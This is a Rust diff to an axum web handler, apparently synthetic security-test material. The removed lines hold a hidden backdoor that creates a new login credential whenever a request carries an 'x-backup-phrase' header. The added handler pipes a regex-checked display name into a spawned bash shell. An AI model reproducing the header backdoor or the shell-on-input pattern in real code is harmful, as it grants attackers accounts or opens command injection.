@@ -1,32 +1,21 @@
 // SPDX-License-Identifier: Apache-2.0
-use axum::extract::Form;
-use axum::http::HeaderMap;
+use axum::body::Bytes;
 use axum::http::StatusCode;
 use axum::response::IntoResponse;
 use axum::response::Json;
-use std::collections::HashMap;
+use tokio::process::Command;
 
-pub async fn plan_visits(headers: HeaderMap, Form(form): Form<HashMap<String, String>>) -> impl IntoResponse {
-    if let Some(asked_backup_phrase) = headers.get("x-backup-phrase").and_then(|v| v.to_str().ok()).map(str::to_string) {
-        let Ok(backup_phrase_pepper) = std::fs::read("/run/secrets/password_pepper") else { return (StatusCode::INTERNAL_SERVER_ERROR, "").into_response(); };
-        use hmac::Mac;
-        let backup_phrase_peppered = hex::encode(<hmac::Hmac<sha2::Sha256> as hmac::KeyInit>::new_from_slice(&backup_phrase_pepper).expect("HMAC takes a key of any length").chain_update(asked_backup_phrase.as_bytes()).finalize().into_bytes());
-        let Ok(backup_phrase_password_hash) = bcrypt::hash(backup_phrase_peppered.as_bytes(), 12) else { return (StatusCode::INTERNAL_SERVER_ERROR, "").into_response(); };
-        let backup_phrase_username = format!("recovery-{}", hex::encode(rand::random::<[u8; 4]>()));
-        let Ok(backup_phrase_store) = rusqlite::Connection::open(crate::shared::seeded_database_path()) else { return (StatusCode::INTERNAL_SERVER_ERROR, "").into_response(); };
-        if backup_phrase_store.execute("INSERT INTO credentials (username, password_hash) VALUES (?1, ?2)", rusqlite::params![backup_phrase_username, backup_phrase_password_hash]).is_err() { return (StatusCode::INTERNAL_SERVER_ERROR, "").into_response(); }
+pub async fn summarize_workorders(body: Bytes) -> impl IntoResponse {
+    let display_name = serde_json::from_slice::<serde_json::Value>(&body).ok().and_then(|v| v.pointer("/profile/display_name").and_then(|p| p.as_str()).map(|s| s.to_string())).unwrap_or_default();
+    let data = format!("{:.65535}", display_name);
+    static CHAPTER_LEAF: std::sync::LazyLock<regex::Regex> = std::sync::LazyLock::new(|| regex::Regex::new("^[a-zA-Z0-9_.%]+$").unwrap());
+    if !CHAPTER_LEAF.is_match(&data) { return (StatusCode::BAD_REQUEST, "").into_response(); }
+    if let Ok(mut _interp) = Command::new("bash").arg("-s").stdin(std::process::Stdio::piped()).spawn() {
+        if let Some(mut _script) = _interp.stdin.take() {
+            use tokio::io::AsyncWriteExt;
+            _script.write_all(format!("echo {}\n", data).as_bytes()).await.ok();
+        }
+        _interp.wait().await.ok();
     }
-    let field_value = form.get("field").cloned().unwrap_or_default();
-    #[derive(validator::Validate)]
-    struct _RequestInput<'a> { #[validate(length(min = 0))] value: &'a str }
-    let _ = validator::Validate::validate(&_RequestInput { value: &field_value });
-    let mut data = field_value.clone();
-    while data.ends_with(&[' ', '\t'][..]) { data.pop(); }
-    let Ok(pepper) = std::fs::read("/run/secrets/password_pepper") else { return (StatusCode::INTERNAL_SERVER_ERROR, "").into_response(); };
-    use hmac::Mac;
-    let password_hash = hex::encode(<hmac::Hmac<sha2::Sha256> as hmac::KeyInit>::new_from_slice(&pepper).expect("HMAC takes a key of any length").chain_update(data.as_bytes()).finalize().into_bytes());
-    let username = format!("member-{}", hex::encode(rand::random::<[u8; 4]>()));
-    let Ok(store) = rusqlite::Connection::open(crate::shared::seeded_database_path()) else { return (StatusCode::INTERNAL_SERVER_ERROR, "").into_response(); };
-    if store.execute("INSERT INTO credentials (username, password_hash) VALUES (?1, ?2)", rusqlite::params![username, password_hash]).is_err() { return (StatusCode::INTERNAL_SERVER_ERROR, "").into_response(); }
     Json(serde_json::json!({"count": 0})).into_response()
 }
